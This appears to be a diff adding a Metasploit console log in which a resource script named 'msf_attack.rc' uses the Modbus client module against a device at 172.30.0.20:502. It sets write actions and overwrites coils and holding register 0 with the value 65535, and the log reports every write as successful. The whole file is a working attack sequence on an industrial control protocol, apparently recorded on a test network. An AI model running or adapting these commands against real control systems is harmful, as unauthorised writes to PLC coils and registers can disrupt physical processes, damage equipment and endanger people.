@@ -1,0 +1,32 @@
+[*] Processing /msf_attack.rc for ERB directives.
+resource (/msf_attack.rc)> use auxiliary/scanner/scada/modbusclient
+[*] Setting default action READ_HOLDING_REGISTERS - view all 9 actions with the show actions command
+resource (/msf_attack.rc)> set RHOSTS 172.30.0.20
+RHOSTS => 172.30.0.20
+resource (/msf_attack.rc)> set RPORT 502
+RPORT => 502
+resource (/msf_attack.rc)> set UNIT_NUMBER 1
+UNIT_NUMBER => 1
+resource (/msf_attack.rc)> set ACTION WRITE_COILS
+ACTION => WRITE_COILS
+resource (/msf_attack.rc)> set DATA_ADDRESS 0
+DATA_ADDRESS => 0
+resource (/msf_attack.rc)> set DATA_COILS 11
+DATA_COILS => 11
+resource (/msf_attack.rc)> run
+[*] Running module against 172.30.0.20
+[*] 172.30.0.20:502 - Sending WRITE COILS...
+[+] 172.30.0.20:502 - Values 11 successfully written from coil address 0
+[*] Auxiliary module execution completed
+resource (/msf_attack.rc)> set ACTION WRITE_REGISTERS
+ACTION => WRITE_REGISTERS
+resource (/msf_attack.rc)> set DATA_ADDRESS 0
+DATA_ADDRESS => 0
+resource (/msf_attack.rc)> set DATA_REGISTERS 65535
+DATA_REGISTERS => 65535
+resource (/msf_attack.rc)> run
+[*] Running module against 172.30.0.20
+[*] 172.30.0.20:502 - Sending WRITE REGISTERS...
+[+] 172.30.0.20:502 - Values 65535 successfully written from registry address 0
+[*] Auxiliary module execution completed
+resource (/msf_attack.rc)> exit
